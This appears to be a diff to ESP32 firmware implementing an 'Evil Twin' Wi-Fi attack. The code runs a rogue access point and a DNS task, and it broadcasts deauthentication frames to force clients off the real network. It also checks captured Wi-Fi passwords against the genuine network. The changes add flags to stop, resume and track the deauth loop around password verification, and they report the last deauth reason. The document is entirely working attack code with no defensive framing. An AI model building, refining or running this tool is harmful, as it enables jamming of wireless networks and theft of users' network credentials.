@@ -71,6 +71,8 @@ static volatile int s_et_verify_state = 0;
 static char s_et_verify_pass[65];
 static char s_et_verify_msg[96];
 static volatile bool s_et_deauth_pause = false;
+static volatile bool s_et_deauth_stop = false;
+static volatile bool s_et_deauth_running = false;
 static volatile int s_et_deauth_sent = 0;
 static volatile int s_et_clients = 0;
 static volatile int s_et_last_reason = 0;
@@ -4183,6 +4185,9 @@ static void et_dns_task(void *arg) {
 static void et_verify_task(void *arg) {
     (void)arg;
     s_et_deauth_pause = true;
+    s_et_deauth_stop = true;
+    for (int i = 0; i < 50 && s_et_deauth_running; i++) vTaskDelay(pdMS_TO_TICKS(20));
+    vTaskDelay(pdMS_TO_TICKS(500));
     esp_wifi_disconnect();
     vTaskDelay(pdMS_TO_TICKS(400));
     wifi_config_t cfg;
@@ -4236,7 +4241,13 @@ static void et_verify_task(void *arg) {
         esp_wifi_disconnect();
         vTaskDelay(pdMS_TO_TICKS(300));
     }
-    s_et_deauth_pause = false;
+    if (s_et_active) {
+        s_et_deauth_stop = false;
+        s_et_deauth_pause = false;
+        if (!s_et_deauth_running) {
+            xTaskCreate(et_deauth_task, "et_deauth", 3072, NULL, 4, NULL);
+        }
+    }
     vTaskDelete(NULL);
 }
 
@@ -4244,7 +4255,8 @@ static void et_deauth_task(void *arg) {
     (void)arg;
     uint8_t frame[26];
     static const uint8_t bcast[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
-    while (s_et_active) {
+    s_et_deauth_running = true;
+    while (s_et_active && !s_et_deauth_stop) {
         if (!s_et_deauth_pause) {
             deauth_frame_build(frame, s_et_bssid, bcast);
             esp_err_t e = esp_wifi_80211_tx(WIFI_IF_AP, frame, 26, true);
@@ -4252,6 +4264,7 @@ static void et_deauth_task(void *arg) {
         }
         vTaskDelay(pdMS_TO_TICKS(300));
     }
+    s_et_deauth_running = false;
     vTaskDelete(NULL);
 }
 
@@ -4334,6 +4347,8 @@ static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
     vTaskDelay(pdMS_TO_TICKS(200));
 
     s_et_dns_run = true;
+    s_et_deauth_stop = false;
+    s_et_deauth_running = false;
     xTaskCreate(et_dns_task, "et_dns", 4096, NULL, 3, NULL);
     xTaskCreate(et_deauth_task, "et_deauth", 3072, NULL, 4, NULL);
     ESP_LOGI(TAG, "Evil Twin started: SSID=%s ch=%d", s_et_ssid, s_et_channel);
@@ -4345,6 +4360,7 @@ static esp_err_t cyber_et_stop_handler(httpd_req_t *req) {
     if (!s_et_active) return send_result(req, true, NULL);
     s_et_active = false;
     s_et_dns_run = false;
+    s_et_deauth_stop = true;
     s_et_verify_state = 0;
     vTaskDelay(pdMS_TO_TICKS(700));
     if (s_sta_connected) { esp_wifi_disconnect(); vTaskDelay(pdMS_TO_TICKS(200)); }
@@ -4373,6 +4389,7 @@ static esp_err_t cyber_et_status_handler(httpd_req_t *req) {
     cJSON_AddNumberToObject(r, "verify_state", s_et_verify_state);
     cJSON_AddStringToObject(r, "verify_msg", s_et_verify_msg);
     cJSON_AddNumberToObject(r, "deauth_sent", s_et_deauth_sent);
+    cJSON_AddNumberToObject(r, "last_reason", s_et_last_reason);
     cJSON *caps = cJSON_CreateArray();
     for (int i = 0; i < s_et_cap_count; i++) {
         cJSON *o = cJSON_CreateObject();
